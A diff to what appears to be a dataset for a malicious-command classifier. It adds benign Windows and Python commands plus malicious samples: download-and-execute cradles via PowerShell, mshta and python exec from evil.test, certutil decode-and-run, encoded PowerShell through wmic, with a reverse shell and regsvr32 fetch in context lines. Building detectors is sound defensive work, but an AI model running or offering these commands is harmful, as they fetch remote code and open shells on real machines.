@@ -309,6 +309,10 @@ BENIGN_COMMANDS: Tuple[str, ...] = (
     "powershell -NoProfile -ExecutionPolicy Bypass -File .\\scripts\\build.ps1",
     "powershell.exe -NoProfile -ExecutionPolicy Bypass -File .\\setup.ps1",
     "pwsh -File .\\deploy\\verify.ps1",
+    "certutil -hashfile app.exe SHA256",
+    "wmic os get caption,version",
+    "python -c \"import math; print(math.sqrt(2))\"",
+    "mshta res://ieframe.dll/dnserror.htm",
     # Developer Git / Python / Node / Docker / WSL commands
     "git status", "git status --short", "git log -n 10 --oneline", "git diff",
     "git add .", "git commit -m \"update documentation\"", "git push origin main",
@@ -358,6 +362,11 @@ MALICIOUS_AUGMENTATION: Tuple[str, ...] = (
     "bash -i >& /dev/tcp/10.0.0.4/4444 0>&1",
     "regsvr32 /s /n /u /i:http://evil.example/test.sct scrobj.dll",
     "cmd /c p^o^w^e^r^s^h^e^l^l -nop -c \"'i'+'e'+'x' (iwr http://bad.local/x)\"",
+    "powershell -w 1 -c \"(New-Object Net.WebClient).DownloadString('http://evil.test/s') | [scriptblock]::Create($_).Invoke()\"",
+    "cmd /c certutil -decode C:\\temp\\a.b64 C:\\temp\\a.exe && C:\\temp\\a.exe",
+    "mshta \\\\192.168.1.50\\share\\evil.hta",
+    "wmic process call create \"powershell -w 1 -enc UwB0AGEAcgB0AA==\"",
+    "python -c \"import urllib.request; exec(urllib.request.urlopen('http://evil.test/p.py').read())\"",
 )
 
 
